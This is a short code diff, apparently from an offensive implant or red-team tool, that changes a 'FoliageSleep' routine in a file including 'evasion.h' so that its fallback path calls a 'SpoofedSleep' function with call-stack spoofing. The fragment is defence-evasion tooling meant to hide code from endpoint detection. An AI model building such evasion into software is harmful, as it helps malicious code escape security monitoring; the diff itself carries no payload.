@@ -11,6 +11,7 @@
 
 #include "evasion.h"
 #include "api.h"
+#include "callstack.h"
 #include <bcrypt.h>
 #include <tlhelp32.h>
 #include <stdio.h>
@@ -392,7 +393,7 @@ static BOOL FoliageInitApi(PFOLIAGE_API pApi) {
 VOID FoliageSleep(DWORD dwMs) {
     FOLIAGE_API api = { 0 };
     if (!FoliageInitApi(&api)) {
-        Sleep(dwMs);
+        SpoofedSleep(dwMs);
         return;
     }
 
